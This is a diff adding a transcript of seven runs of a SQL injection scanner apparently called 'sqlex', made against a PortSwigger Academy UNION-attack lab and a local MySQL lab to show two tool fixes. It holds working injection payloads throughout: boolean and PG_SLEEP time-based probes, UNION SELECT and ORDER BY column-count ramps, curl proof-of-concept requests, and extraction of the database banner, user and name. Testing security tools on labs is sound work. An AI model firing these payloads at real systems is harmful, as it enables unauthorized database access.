@@ -1,0 +1,196 @@
+# LAB-21 transcript — PortSwigger Academy "UNION attack: determining the number of
+# columns returned by the query", plus a local cross-backend check.
+#
+# PROVENANCE. Unlike the other transcripts here, this file is not a single clean
+# re-capture from one build. The Academy instance was torn down (DNS still resolves,
+# the backend refuses connections) while a re-capture was in progress, and Academy
+# URLs are not reissuable. What follows is instead the actual sequence of runs made
+# against it while it was live, verbatim and in order, each labelled with the code
+# state it was made on. That sequence is also the evidence for FIXES #21 and #22, so
+# little is lost by showing it this way.
+#
+# Runs 1-3 are the broken build. Run 4 has the echo-stripping fix (#21). Run 5 has
+# the result-length fix (#22) as well. Runs 6-7 are the local MySQL lab on the final
+# build, after the instance had already expired.
+#
+# One run is missing: the schema walk (-D public --tables, then
+# -T products --columns --count) was in the file that the interrupted re-capture
+# overwrote. Its results -- one table `products`, columns
+# id/category/name/rating/price/image/released/description, 20 rows -- are quoted in
+# the writeup and cross-checked there against hand-driven UNION queries, but its
+# stdout is gone and is not reproduced here.
+
+# ---------------------------------------------------------------------------
+# RUN 1 — broken build, default techniques (BT). Boolean is tried first, is
+# silently discarded at the DBMS-fingerprint gate, and the scan falls through to
+# time-based. Correct answer, seven times the cost. --union-cols is unaffected
+# and reports 3 columns.
+$ sqlex -u https://0a1a00b6042dbd6b82517a0d005e00fb.web-security-academy.net/filter?category=Gifts -b --flush-session --threads 8 -v 2 --union-cols
+
+[INFO] testing 'GET' parameter 'category'
+[SUCCESS] 'category' is vulnerable
+  Backend  : PostgreSQL
+  Technique: time-based blind
+  Title    : PostgreSQL > 8.1 AND time-based blind (comment)
+  Payload  : ' AND 4564=(SELECT 4564 FROM PG_SLEEP(5))--
+  Evidence : baseline mean=0.58s stddev=0.03s max=0.63s threshold=4.38s; sleep(0) avg 0.61s, sleep(5) avg 5.59s, sleep(10) 10.68s — delay scales with the injected value
+
+[POC] curl -sS -k -i 'https://0a1a00b6042dbd6b82517a0d005e00fb.web-security-academy.net/filter?category=Gifts%27%20AND%204564%3D%28SELECT%204564%20FROM%20PG_SLEEP%285%29%29--'
+
+  [PROBE] ' UNION SELECT NULL--                          HTTP 500   5548 bytes  rejected (HTTP 500)
+  [PROBE] ' UNION SELECT NULL,NULL--                     HTTP 500   5548 bytes  rejected (HTTP 500)
+  [PROBE] ' UNION SELECT NULL,NULL,NULL--                HTTP 200   8195 bytes  accepted
+  [PROBE] ' ORDER BY 1--                                 HTTP 200   8119 bytes  accepted
+  [PROBE] ' ORDER BY 2--                                 HTTP 200   8119 bytes  accepted
+  [PROBE] ' ORDER BY 3--                                 HTTP 200   8119 bytes  accepted
+  [PROBE] ' ORDER BY 4--                                 HTTP 500   5548 bytes  rejected (HTTP 500)
+[INFO] query returns 3 columns
+[INFO] confirmed by both ramps: UNION SELECT padding = 3, highest in-range ORDER BY ordinal = 3
+[INFO] union payload: ' UNION SELECT NULL,NULL,NULL--
+
+[STATS] 588 requests in 384.8s
+
+
+# ---------------------------------------------------------------------------
+# RUN 2 — broken build, boolean only. With no time-based fallback available the
+# same failure reports the target as not injectable at all.
+$ sqlex -u https://0a1a00b6042dbd6b82517a0d005e00fb.web-security-academy.net/filter?category=Gifts -b --flush-session --threads 8 -t B -v 2 --union-cols
+
+[INFO] testing 'GET' parameter 'category'
+[WARNING] parameter 'category' does not appear to be injectable
+
+[CRITICAL] no injectable parameters found
+
+[STATS] 459 requests in 271.7s
+
+
+# ---------------------------------------------------------------------------
+# RUN 3 — broken build, -v 3. The verbosity level added to diagnose this names
+# the gate that rejected each payload. Truncated to the first decisions; the
+# rest of the file is the same three lines repeating over the payload list.
+$ sqlex -u https://0a1a00b6042dbd6b82517a0d005e00fb.web-security-academy.net/filter?category=Gifts -b --flush-session -t B -v 3
+
+[INFO] testing 'GET' parameter 'category'
+  [BOOL]  AND 01953=1953                            no-split     true=200/7012B false=200/7012B
+  [BOOL]  AND 09189=9189-- wXyW                     no-split     true=200/7019B false=200/7019B
+  [BOOL] ' AND 09143=9143-- wXyW                    split        Page Ratio
+  [BOOL] ' AND 09143=9143-- wXyW                    unfingerprinted no DBMS probe rendered both the true and the false page
+  [BOOL] " AND 08373=8373-- wXyW                    split        Page Ratio
+  [BOOL] " AND 08373=8373-- wXyW                    unconfirmed  arithmetic control conditions did not reproduce the split
+  [... 400+ further payloads, same outcome ...]
+[CRITICAL] no injectable parameters found
+
+[STATS] 419 requests in 249.5s
+
+
+# ---------------------------------------------------------------------------
+# RUN 4 — with FIXES #21. Boolean is now kept: PostgreSQL, 146 requests instead
+# of 588. The banner is still wrong ('P') -- that is FIXES #22, not yet fixed.
+$ sqlex -u https://0a1a00b6042dbd6b82517a0d005e00fb.web-security-academy.net/filter?category=Gifts -b --flush-session -t B -v 3 --threads 8 --union-cols --banner --current-user --current-db
+
+[INFO] testing 'GET' parameter 'category'
+  [BOOL]  AND 03827=3827                            no-split     true=200/7012B false=200/7012B
+  [BOOL]  AND 07954=7954-- wXyW                     no-split     true=200/7019B false=200/7019B
+  [BOOL] ' AND 08851=8851-- wXyW                    split        Page Ratio
+[SUCCESS] 'category' is vulnerable
+  Backend  : PostgreSQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  : ' AND 08851=8851-- wXyW
+  Evidence : true/false pair differentiated by Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'https://0a1a00b6042dbd6b82517a0d005e00fb.web-security-academy.net/filter?category=Gifts%27%20AND%2008851%3D8851--%20wXyW'
+
+  [PROBE] ' UNION SELECT NULL-- wXyW                     HTTP 500   5548 bytes  rejected (HTTP 500)
+  [PROBE] ' UNION SELECT NULL,NULL-- wXyW                HTTP 500   5548 bytes  rejected (HTTP 500)
+  [PROBE] ' UNION SELECT NULL,NULL,NULL-- wXyW           HTTP 200   8200 bytes  accepted
+  [PROBE] ' ORDER BY 1-- wXyW                            HTTP 200   8124 bytes  accepted
+  [PROBE] ' ORDER BY 2-- wXyW                            HTTP 200   8124 bytes  accepted
+  [PROBE] ' ORDER BY 3-- wXyW                            HTTP 200   8124 bytes  accepted
+  [PROBE] ' ORDER BY 4-- wXyW                            HTTP 500   5548 bytes  rejected (HTTP 500)
+[INFO] query returns 3 columns
+[INFO] confirmed by both ramps: UNION SELECT padding = 3, highest in-range ORDER BY ordinal = 3
+[INFO] union payload: ' UNION SELECT NULL,NULL,NULL-- wXyW
+[INFO] banner: 'P'
+[INFO] current user: 'peter'
+[INFO] current database: 'public'
+
+[STATS] 146 requests in 52.8s
+
+
+# ---------------------------------------------------------------------------
+# RUN 5 — with FIXES #22 as well. The 134-character banner comes out whole.
+$ sqlex -u https://0a1a00b6042dbd6b82517a0d005e00fb.web-security-academy.net/filter?category=Gifts -b --flush-session -t B --threads 8 --banner --current-user --current-db
+
+[INFO] testing 'GET' parameter 'category'
+[SUCCESS] 'category' is vulnerable
+  Backend  : PostgreSQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  : ' AND 07870=7870-- wXyW
+  Evidence : true/false pair differentiated by Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'https://0a1a00b6042dbd6b82517a0d005e00fb.web-security-academy.net/filter?category=Gifts%27%20AND%2007870%3D7870--%20wXyW'
+
+[INFO] banner: 'PostgreSQL 12.22 (Ubuntu 12.22-0ubuntu0.20.04.4) on x86_64-pc-linux-gnu, compiled by gcc (Ubuntu 9.4.0-1ubuntu1~20.04.2) 9.4.0, 64-bit'
+[INFO] current user: 'peter'
+[INFO] current database: 'public'
+
+[STATS] 1036 requests in 123.5s
+
+
+# ---------------------------------------------------------------------------
+# RUN 6 — final build, local MySQL lab, cross-backend and cross-rejection-mode
+# check. Query: SELECT id,name,category,price FROM products WHERE id = <inj> AND released=1
+# Errors are swallowed (200 + empty result set), and the injection point is
+# followed by more of the statement. With the vector's own empty suffix no UNION
+# can parse and MySQL reads every ORDER BY ordinal as an expression, so neither
+# ramp finds a boundary. The tool withholds the count instead of reporting its
+# probe ceiling, and names the reason.
+$ sqlex -u http://127.0.0.1:8000/mysql/product?id=1 -t B -b --flush-session --union-cols
+
+[INFO] testing 'GET' parameter 'id'
+[SUCCESS] 'id' is vulnerable
+  Backend  : MySQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  :  AND 02848=2848
+  Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/mysql/product?id=1%20AND%2002848%3D2848'
+
+[WARNING] --union-cols: no column count up to 30
+[WARNING] every ORDER BY ordinal was accepted, so the ramp never found a boundary; the ordinal is probably being parsed as an expression, not a column position
+[HINT] the confirmed vector ends with "", not a comment: the rest of the original statement still follows the injection point and no UNION will parse ahead of it. Retry with --suffix '-- ' (or '#').
+
+[STATS] 80 requests in 1.3s
+
+# ---------------------------------------------------------------------------
+# RUN 7 — same target, comment terminator forced. Ground truth is 4 columns.
+# Note the rejection reason: 'false page', not a status code.
+$ sqlex -u http://127.0.0.1:8000/mysql/product?id=1 -t B -b --flush-session --union-cols --suffix '-- ' -v 2
+
+[INFO] testing 'GET' parameter 'id'
+[SUCCESS] 'id' is vulnerable
+  Backend  : MySQL
+  Technique: boolean-based blind
+  Title    : Boolean-based blind - Parameter replace (original value)
+  Payload  : (SELECT (CASE WHEN (07513=7513) THEN 1 ELSE (SELECT 09567 UNION SELECT 08652) END))-- 
+  Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/mysql/product?id=%28SELECT%20%28CASE%20WHEN%20%2807513%3D7513%29%20THEN%201%20ELSE%20%28SELECT%2009567%20UNION%20SELECT%2008652%29%20END%29%29--%20'
+
+  [PROBE]  UNION SELECT NULL--                           HTTP 200    181 bytes  rejected (false page)
+  [PROBE]  UNION SELECT NULL,NULL--                      HTTP 200    181 bytes  rejected (false page)
+  [PROBE]  UNION SELECT NULL,NULL,NULL--                 HTTP 200    181 bytes  rejected (false page)
+  [PROBE]  UNION SELECT NULL,NULL,NULL,NULL--            HTTP 200    248 bytes  accepted
+  [PROBE]  ORDER BY 1--                                  HTTP 200    208 bytes  accepted
+  [PROBE]  ORDER BY 2--                                  HTTP 200    208 bytes  accepted
+  [PROBE]  ORDER BY 3--                                  HTTP 200    208 bytes  accepted
+  [PROBE]  ORDER BY 4--                                  HTTP 200    208 bytes  accepted
+  [PROBE]  ORDER BY 5--                                  HTTP 200    181 bytes  rejected (false page)
+[INFO] query returns 4 columns
+[INFO] confirmed by both ramps: UNION SELECT padding = 4, highest in-range ORDER BY ordinal = 4
+[INFO] union payload:  UNION SELECT NULL,NULL,NULL,NULL-- 
+
+[STATS] 37 requests in 0.8s
